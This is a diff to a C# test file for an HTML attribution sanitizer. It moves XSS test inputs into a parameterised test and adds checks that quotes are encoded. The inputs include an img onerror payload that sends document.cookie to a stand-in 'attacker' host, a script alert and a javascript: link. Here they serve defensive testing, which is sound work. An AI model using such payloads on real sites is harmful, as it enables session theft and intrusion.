@@ -24,27 +24,6 @@ public class AttributionSanitizerTests
     }
 
     [Test]
-    public async Task Sanitize_UntrustedString_AngleBracketsEncoded()
-    {
-        // SK-server-supplied attribution. The safety guarantee is that
-        // <, >, ", ' are encoded so no <img> tag can form. The literal
-        // text "onerror=" survives encoding (as a plain string outside
-        // any tag), which is harmless: with no tag, it's just text.
-        const string hostile = "<img src=x onerror=fetch('//attacker/'+document.cookie)>";
-
-        var result = AttributionSanitizer.Sanitize(hostile, trusted: false);
-
-        // No tag opening / closing - innerHTML renders this as visible
-        // text rather than an executing element.
-        await Assert.That(result).DoesNotContain("<img");
-        await Assert.That(result).DoesNotContain("</img");
-        await Assert.That(result).Contains("&lt;img");
-        // Quotes also encoded so an attribute couldn't smuggle a value
-        // through if a renderer un-escaped it first.
-        await Assert.That(result).DoesNotContain("'");
-    }
-
-    [Test]
     public async Task Sanitize_UntrustedPlainAscii_PassesThroughReadably()
     {
         // The expected real-world SK-attribution value: a plain ASCII
@@ -75,7 +54,9 @@ public class AttributionSanitizerTests
         await Assert.That(result).Contains("2026 Acme Charts");
     }
 
+    // Without a tag, what a hostile one says is text like any other.
     [Test]
+    [Arguments("<img src=x onerror=fetch('//attacker/'+document.cookie)>", "<img", "&lt;img")]
     [Arguments("<script>alert(1)</script>", "<script", "&lt;script")]
     // no link forms, so no javascript: URL to follow
     [Arguments("<a href=\"javascript:alert(1)\">click</a>", "<a ", "&lt;a")]
@@ -85,6 +66,9 @@ public class AttributionSanitizerTests
 
         await Assert.That(result).DoesNotContain(tag);
         await Assert.That(result).Contains(encoded);
+        // Quotes too, so that no attribute gets a value should a renderer
+        // decode it once first.
+        await Assert.That(result).DoesNotContain("'").And.DoesNotContain("\"");
     }
 
     [Test]
